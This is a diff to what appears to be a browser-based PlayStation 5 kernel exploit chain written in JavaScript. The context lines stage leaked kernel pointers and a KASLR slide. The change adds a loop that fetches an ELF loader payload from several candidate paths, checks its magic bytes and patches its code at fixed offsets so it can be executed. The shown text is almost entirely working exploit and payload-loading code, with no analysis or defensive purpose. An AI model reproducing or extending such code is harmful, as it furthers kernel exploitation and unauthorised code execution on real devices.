@@ -6299,12 +6299,29 @@ stage_write64(stage_view, 0x1D400 + 0x18, p12KpPipeObj);
 stage_write64(stage_view, 0x1D400 + 0x20, p12KdataBase);
 stage_write64(stage_view, 0x1D400 + 0x28, BigInt(stage.backing + 0x1D520));
 probePost('p12esc2-pa-ready', `lastWr=0x${p12KpRb.toString(16)}|args=0x${(stage.backing + 0x1D400).toString(16)}|getpid=0x${p12GetpidAddr.toString(16)}|rwpipe=${p12LdPipeRfd},${p12LdPipeWfd}|rwpair=${p12LdMaster},${p12LdVictim}|kpipe=0x${p12KpPipeObj.toString(16)}|kdata=0x${p12KdataBase.toString(16)}|slide=0x${p12fdSlide.toString(16)}|k1=${k1Count}`);
-// Fetch ps5-elfldr.elf from server root via sync XHR, load ELF image into large jitshm, and execute entry with payload_args
-p12Xhr = new XMLHttpRequest(); p12Xhr.open('GET', '/elfldr.elf', false); p12Xhr.overrideMimeType('text/plain; charset=x-user-defined'); p12Xhr.send(null);
-p12XhrStatus = p12Xhr.status; p12ElfBin = p12Xhr.responseText || '';
+// Fetch elfldr.elf via sync XHR. Try several candidate paths so it works whether
+// the page is served from the domain root or a subpath (e.g. GitHub Pages at
+// /elnino/) — the relative candidates resolve against the page's directory. Use
+// the first candidate that returns a real ELF (magic 7f 45 4c 46), so a 404 HTML
+// page (which would also have a 200 on some hosts) is skipped, not mistaken for it.
+p12ElfBin = ''; p12XhrStatus = 0; var p12ElfUrlUsed = '';
+var p12ElfCandidates = ['elfldr.elf', './elfldr.elf', '/elfldr.elf', '../elfldr.elf'];
+for (var p12Ci = 0; p12Ci < p12ElfCandidates.length; p12Ci++) {
+  try {
+    p12Xhr = new XMLHttpRequest();
+    p12Xhr.open('GET', p12ElfCandidates[p12Ci], false);
+    p12Xhr.overrideMimeType('text/plain; charset=x-user-defined');
+    p12Xhr.send(null);
+  } catch (p12Ce) { continue; }
+  var p12Rt = p12Xhr.responseText || '';
+  p12XhrStatus = p12Xhr.status;
+  if (p12Rt.length > 0x1000 && p12Rt.charCodeAt(0) === 0x7f && p12Rt.charCodeAt(1) === 0x45 && p12Rt.charCodeAt(2) === 0x4c && p12Rt.charCodeAt(3) === 0x46) {
+    p12ElfBin = p12Rt; p12ElfUrlUsed = p12ElfCandidates[p12Ci]; break;
+  }
+}
 p12ElfRaw = new Uint8Array(p12ElfBin.length);
 for (p12DumpI = 0; p12DumpI < p12ElfRaw.length; p12DumpI++) { p12XhrChar = p12ElfBin.charCodeAt(p12DumpI); p12ElfRaw[p12DumpI] = p12XhrChar >= 0xF780 ? (p12XhrChar - 0xF780 + 0x80) : (p12XhrChar & 0xff); }
-probePost('p12esc2-elx-fetch', `status=${p12XhrStatus}|len=${p12ElfRaw.length}|magic=${p12ElfRaw.length >= 4 ? (p12ElfRaw[0].toString(16) + p12ElfRaw[1].toString(16) + p12ElfRaw[2].toString(16) + p12ElfRaw[3].toString(16)) : 'NF'}|rx=0x${p12LdRx.toString(16)}|rw=0x${p12LdRw.toString(16)}`);
+probePost('p12esc2-elx-fetch', `url=${p12ElfUrlUsed || 'none'}|status=${p12XhrStatus}|len=${p12ElfRaw.length}|magic=${p12ElfRaw.length >= 4 ? (p12ElfRaw[0].toString(16) + p12ElfRaw[1].toString(16) + p12ElfRaw[2].toString(16) + p12ElfRaw[3].toString(16)) : 'NF'}|rx=0x${p12LdRx.toString(16)}|rw=0x${p12LdRw.toString(16)}`);
 if (p12ElfRaw.length > 0x1000 && p12ElfRaw[0] === 0x7f && p12ElfRaw[1] === 0x45 && p12ElfRaw[2] === 0x4c && p12ElfRaw[3] === 0x46) {
  if (p12PatchMain) { p12ElfRaw[0x4000] = 0x31; p12ElfRaw[0x4001] = 0xc0; p12ElfRaw[0x4002] = 0xc3; }
  if (p12PatchStopInit) { p12ElfRaw[0x8a06] = 0xe9; p12ElfRaw[0x8a07] = 0x9d; p12ElfRaw[0x8a08] = 0xff; p12ElfRaw[0x8a09] = 0xff; p12ElfRaw[0x8a0a] = 0xff; }
